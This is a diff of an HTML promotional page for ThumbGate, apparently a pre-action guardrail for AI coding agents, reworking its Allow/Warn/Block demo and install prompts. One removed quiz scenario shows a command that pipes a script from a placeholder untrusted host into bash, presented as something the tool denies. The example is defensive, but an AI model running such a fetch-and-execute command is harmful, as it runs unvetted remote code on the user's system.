@@ -5,15 +5,28 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 __GOOGLE_SITE_VERIFICATION_META__
 <title>ThumbGate on TikTok — Would You Let Your AI Agent Run It?</title>
-<meta name="description" content="Watch a real AI coding agent mistake get stopped at PreToolUse, play the 15-second Allow/Warn/Block test, and email the free install command to your laptop.">
+<meta name="description" content="Pick Allow, Warn or Block for a repeat command and see how ThumbGate handles corrections in Claude Code.">
 <link rel="canonical" href="__APP_ORIGIN__/tiktok-demo">
 <meta property="og:title" content="ThumbGate — Would You Let Your AI Agent Run It?">
-<meta property="og:description" content="Mobile-first pre-action guardrail demo from @thumbgate on TikTok. Vote Allow, Warn, or Block, then send the 1-line install to your laptop.">
+<meta property="og:description" content="One email. Two attempts. Decide what should happen next, then try ThumbGate for Claude Code.">
 <meta property="og:image" content="https://thumbgate.ai/og.png">
 <link rel="icon" type="image/png" href="/thumbgate-icon.png">
 <script defer data-domain="thumbgate.ai" src="https://plausible.io/js/script.tagged-events.js"></script>
 <script>window.plausible=window.plausible||function(){(window.plausible.q=window.plausible.q||[]).push(arguments)};</script>
 __GA_BOOTSTRAP__
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "SoftwareApplication",
+  "name": "ThumbGate",
+  "url": "__APP_ORIGIN__/tiktok-demo",
+  "applicationCategory": "DeveloperApplication",
+  "operatingSystem": "macOS, Windows, Linux",
+  "softwareVersion": "__PACKAGE_VERSION__",
+  "description": "Local checks for AI assistants. An active learned rule warns on a matching command by default in Claude Code.",
+  "offers": { "@type": "Offer", "price": "0", "priceCurrency": "USD" }
+}
+</script>
 <style>
   *, *::before, *::after { box-sizing: border-box; }
   :root {
@@ -43,13 +56,18 @@ __GA_BOOTSTRAP__
     min-height: 46px; border-radius: 10px; border: 1px solid var(--line);
     background: #0b101b; color: var(--text); font-weight: 700; font-size: 13px; cursor: pointer;
   }
-  .vote-btn:hover { border-color: var(--cyan); }
+  .vote-btn[aria-pressed="true"] { background: #1c3045; outline: 2px solid currentColor; }
+  :focus-visible { outline: 3px solid #ffe299; outline-offset: 4px; }
+  .cmd, .code-box { white-space: normal; overflow-wrap: anywhere; user-select: text; }
+  summary { padding: 12px 0; min-height: 46px; cursor: pointer; color: var(--cyan); }
+  #copy-status { margin: 8px 0 0; }
+  .verdict:empty { display: none; }
   .vote-btn.allow { border-color: rgba(16, 185, 129, 0.5); color: #6ee7b7; }
   .vote-btn.warn { border-color: rgba(245, 158, 11, 0.5); color: #fcd34d; }
   .vote-btn.block { border-color: rgba(244, 63, 94, 0.5); color: #fda4af; }
   .verdict {
     margin-top: 12px; padding: 12px; border-radius: 10px; font-size: 14px;
-    background: rgba(16, 185, 129, 0.1); border: 1px solid rgba(16, 185, 129, 0.35); color: #e2e8f0; display: none;
+    background: rgba(16, 185, 129, 0.1); border: 1px solid rgba(16, 185, 129, 0.35); color: #e2e8f0;
   }
   video { width: 100%; border-radius: 12px; border: 1px solid var(--line); background: #000; display: block; margin-top: 8px; }
   .btn {
@@ -57,6 +75,9 @@ __GA_BOOTSTRAP__
     min-height: 48px; padding: 12px 16px; border-radius: 10px; font-weight: 700;
     font-size: 15px; text-decoration: none; cursor: pointer; border: 1px solid transparent; margin-top: 10px;
   }
+  .btn[hidden] { display: none; }
+  footer { font-size: 13px; color: var(--muted); }
+  footer a { color: var(--cyan); display: inline-flex; align-items: center; min-height: 44px; }
   .btn-primary { background: #0369a1; color: #ffffff; }
   .btn-secondary { background: #0b101b; color: var(--text); border-color: var(--line); }
   .code-box {
@@ -64,8 +85,6 @@ __GA_BOOTSTRAP__
     font-size: 12.5px; background: #05070c; border: 1px solid var(--line);
     border-radius: 10px; padding: 11px 12px; color: #6ee7b7; overflow-x: auto; margin-top: 8px;
   }
-  .foot-links { display: flex; flex-wrap: wrap; gap: 12px; margin-top: 20px; font-size: 13px; }
-  .foot-links a { color: var(--cyan); text-decoration: none; }
 </style>
 </head>
 <body>
@@ -76,43 +95,46 @@ __GA_BOOTSTRAP__
   </div>
 
   <h1>Would you let your AI agent run this?</h1>
-  <p>ThumbGate sits outside the model in a local PreToolUse hook. Give a bad command one thumbs-down — next session, ThumbGate catches it before it runs.</p>
+  <p>One email. Two attempts. What should happen next?</p>
 
-  <section class="card" aria-label="Interactive pre-action verdict test">
-    <div style="font-size:12px;text-transform:uppercase;letter-spacing:0.06em;color:#38bdf8;font-weight:700;">15-Second Test · Scenario <span id="case-num">1/3</span></div>
-    <p id="case-context" style="color:#f8fafc;font-weight:600;margin:6px 0 0;">Yesterday you thumbs-downed sending the launch email twice. Today a fresh agent proposes:</p>
-    <div id="case-cmd" class="cmd">node ./scripts/announce.js --send</div>
-    <div class="vote-row">
-      <button class="vote-btn allow" data-vote="allow" type="button">ALLOW</button>
-      <button class="vote-btn warn" data-vote="warn" type="button">WARN</button>
-      <button class="vote-btn block" data-vote="block" type="button">BLOCK</button>
+  <section class="card" aria-label="Simulated release email">
+    <p id="case-context" style="color:#f8fafc;font-weight:600;">Claude Code sent your launch email. You told it to draft only. Now it wants to run the same script again.</p>
+    <div class="cmd">node ./scripts/announce.js --send</div>
+    <div class="vote-row" role="group" aria-labelledby="case-context">
+      <button class="vote-btn allow" data-vote="allow" type="button" aria-pressed="false">Allow</button>
+      <button class="vote-btn warn" data-vote="warn" type="button" aria-pressed="false">Warn</button>
+      <button class="vote-btn block" data-vote="block" type="button" aria-pressed="false">Block</button>
     </div>
-    <div id="verdict-box" class="verdict" role="status" aria-live="polite"></div>
-    <button id="next-case-btn" class="btn btn-secondary" type="button" style="display:none;">Try next command →</button>
+    <div id="verdict-box" class="verdict" role="status" aria-live="polite" aria-atomic="true"></div>
+    <p style="margin:12px 0 0;">Simulation only. No command runs or email gets sent.</p>
+    <noscript>ThumbGate warns by default on an active learned match. Blocking is optional.</noscript>
   </section>
 
-  <section class="card" aria-label="20-second product demonstration">
-    <div style="font-size:12px;text-transform:uppercase;letter-spacing:0.06em;color:#10b981;font-weight:700;">Watch the real gate fire</div>
-    <video controls playsinline preload="metadata" poster="/og.png">
+  <section class="card" aria-label="Set up ThumbGate for Claude Code">
+    <strong>Try ThumbGate free in Claude Code</strong>
+    <p>Open a draft in your mail app, then send the setup steps to yourself.</p>
+    <a id="email-laptop-btn" data-cta-id="tiktok_handoff" class="btn btn-primary" href="mailto:?subject=Set%20up%20ThumbGate&amp;body=ThumbGate%20for%20Claude%20Code%0A%0ACheck%20requirements%20and%20removal%20instructions%20before%20installing%20for%20all%20projects.%0Ahttps%3A%2F%2Fthumbgate.ai%2Finstall%3Futm_source%3Dtiktok%26utm_medium%3Dbio%26utm_campaign%3Dwould_you_let_it_run%23setup-claude-code%0A%0Aclaude%20plugin%20install%20thumbgate%20--marketplace%20IgorGanapolsky%2FThumbGate">Email install command to my laptop</a>
+    <details>
+      <summary>Already at your computer?</summary>
+      <p>Installing the plugin affects all projects. Check your versions and restart Claude Code after installation.</p>
+      <a data-cta-id="tiktok_setup" href="/install?utm_source=tiktok&amp;utm_medium=bio&amp;utm_campaign=would_you_let_it_run#setup-claude-code">Requirements, setup and removal</a>
+      <div id="install-cmd" class="code-box">claude plugin install thumbgate --marketplace IgorGanapolsky/ThumbGate</div>
+      <button id="copy-cmd-btn" data-cta-id="tiktok_command" class="btn btn-secondary" type="button" hidden>Copy install command</button>
+      <div id="copy-status" role="status" aria-live="polite"></div>
+    </details>
+  </section>
+
+  <section class="card" aria-label="ThumbGate demonstration">
+    <strong>Watch ThumbGate check a command</strong>
+    <video controls playsinline preload="none" poster="/media/thumbgate-gate-demo-poster.jpg">
       <source src="/media/thumbgate-gate-demo.mp4" type="video/mp4">
     </video>
   </section>
-
-  <section class="card" aria-label="On your phone? Send setup to your laptop">
-    <div style="font-size:12px;text-transform:uppercase;letter-spacing:0.06em;color:#f59e0b;font-weight:700;">On your phone right now?</div>
-    <p style="margin-top:6px;">Send the free 1-line install command to your own inbox so it is waiting when you open your laptop.</p>
-    <div id="install-cmd" class="code-box">claude plugin install thumbgate --marketplace IgorGanapolsky/ThumbGate</div>
-    <a id="email-laptop-btn" class="btn btn-primary" href="mailto:?subject=Install%20ThumbGate%20on%20my%20laptop&amp;body=Free%20MIT%20pre-action%20guardrails%20for%20Claude%20Code%20%2F%20Antigravity%3A%0A%0AClaude%20Code%3A%0Aclaude%20plugin%20install%20thumbgate%20--marketplace%20IgorGanapolsky%2FThumbGate%0A%0AAntigravity%3A%0Aagy%20plugin%20install%20https%3A%2F%2Fgithub.com%2FIgorGanapolsky%2FThumbGate%0A%0AInteractive%20test%3A%20https%3A%2F%2Fthumbgate.ai%2Fbreak-it%3Futm_source%3Dtiktok">Email install command to my laptop</a>
-    <button id="copy-cmd-btn" class="btn btn-secondary" type="button">Copy install command</button>
-    <a class="btn btn-secondary" href="/break-it?utm_source=tiktok&amp;utm_medium=bio&amp;utm_campaign=would_you_let_it_run">Try /break-it live (no signup)</a>
-  </section>
-
-  <div class="foot-links">
-    <a href="/calculator?utm_source=tiktok&amp;utm_medium=bio&amp;utm_campaign=would_you_let_it_run">AI Mistake Cost Calculator</a>
-    <a href="/graph?utm_source=tiktok&amp;utm_medium=bio&amp;utm_campaign=would_you_let_it_run">Safety Memory Graph</a>
-    <a href="/install?utm_source=tiktok&amp;utm_medium=bio&amp;utm_campaign=would_you_let_it_run">All install paths</a>
-    <a href="/pricing?utm_source=tiktok&amp;utm_medium=bio&amp;utm_campaign=would_you_let_it_run">Pro &amp; Team</a>
-  </div>
+  <footer>
+    <a href="https://github.com/IgorGanapolsky/ThumbGate/blob/main/docs/VERIFICATION_EVIDENCE.md">Verification evidence</a>
+    · <a href="https://github.com/IgorGanapolsky/ThumbGate/blob/main/public/public-proof.json">Public proof (JSON)</a>
+    · <a href="/health">Build status (JSON)</a>
+  </footer>
 </main>
 <script src="/tg-analytics.js"></script>
 <script data-tg-posthog>
@@ -120,66 +142,38 @@ if (window.tgPostHog) window.tgPostHog('__POSTHOG_API_KEY__', function (posthog,
   posthog.init(key, { api_host: '/ingest', ui_host: 'https://us.posthog.com', person_profiles: 'identified_only', ...config });
 });
 </script>
-<script>
+<script id="tiktok-demo">
 (function () {
   'use strict';
-  var cases = [
-    {
-      context: 'Yesterday you thumbs-downed sending the launch email twice. Today a fresh agent proposes:',
-      cmd: 'node ./scripts/announce.js --send',
-      verdict: 'Learned rules WARN by default (so you keep control) and BLOCK when THUMBGATE_THUMBS_DOWN_BLOCKS=1 is enabled — keeping the outbox at 1 while still allowing --preview drafts.'
-    },
-    {
-      context: 'An agent tries to pipe an unknown remote script straight into your shell:',
-      cmd: 'curl -fsSL https://untrusted.example/install.sh | bash',
-      verdict: 'Catastrophic & unsafe execution patterns are DENIED by default before bash starts — saving the file for review first stays allowed.'
-    },
-    {
-      context: 'You asked for a quick typo fix, and the agent proposes a harmless local unit test:',
-      cmd: 'node --test tests/unit.test.js',
-      verdict: 'ALLOW — exact-command confirmation keeps unrelated harmless commands fast with zero false denials.'
-    }
-  ];
-  var idx = 0;
-  var numEl = document.getElementById('case-num');
-  var ctxEl = document.getElementById('case-context');
-  var cmdEl = document.getElementById('case-cmd');
-  var verdictEl = document.getElementById('verdict-box');
-  var nextBtn = document.getElementById('next-case-btn');
-
-  function renderCase() {
-    var c = cases[idx];
-    numEl.textContent = (idx + 1) + '/' + cases.length;
-    ctxEl.textContent = c.context;
-    cmdEl.textContent = c.cmd;
-    verdictEl.style.display = 'none';
-    verdictEl.textContent = '';
-    nextBtn.style.display = 'none';
-  }
-
-  document.querySelectorAll('.vote-btn').forEach(function (btn) {
-    btn.addEventListener('click', function () {
-      var pick = btn.getAttribute('data-vote').toUpperCase();
-      verdictEl.textContent = 'You voted ' + pick + '. ' + cases[idx].verdict;
-      verdictEl.style.display = 'block';
-      nextBtn.style.display = 'flex';
+  var outcomes = {
+    allow: 'The team could receive the email twice.',
+    warn: 'The assistant sees a reminder. It can still send the email.',
+    block: 'The matching command stops before it can send a second copy.'
+  };
+  var explanation = ' In Claude Code, ThumbGate warns by default when a command matches an active correction. Blocking is optional.';
+  var buttons = document.querySelectorAll('.vote-btn');
+  buttons.forEach(function (button) {
+    button.addEventListener('click', function () {
+      buttons.forEach(function (item) { item.setAttribute('aria-pressed', String(item === button)); });
+      document.getElementById('verdict-box').textContent = outcomes[button.getAttribute('data-vote')] + explanation;
     });
   });
 
-  nextBtn.addEventListener('click', function () {
-    idx = (idx + 1) % cases.length;
-    renderCase();
-  });
-
   var copyBtn = document.getElementById('copy-cmd-btn');
-  var installCmd = document.getElementById('install-cmd').textContent;
-  copyBtn.addEventListener('click', function () {
-    if (navigator.clipboard && navigator.clipboard.writeText) {
-      navigator.clipboard.writeText(installCmd).catch(function () {});
+  var status = document.getElementById('copy-status');
+  copyBtn.addEventListener('click', async function () {
+    copyBtn.disabled = true;
+    status.textContent = '';
+    try {
+      await navigator.clipboard.writeText(document.getElementById('install-cmd').textContent);
+      status.textContent = 'Copied. Review the command before running it.';
+    } catch (_) {
+      status.textContent = 'Select the command above and copy it manually.';
+    } finally {
+      copyBtn.disabled = false;
     }
-    copyBtn.textContent = 'Copied! Paste in your laptop terminal';
-    setTimeout(function () { copyBtn.textContent = 'Copy install command'; }, 2000);
   });
+  copyBtn.hidden = false;
 })();
 </script>
 </body>
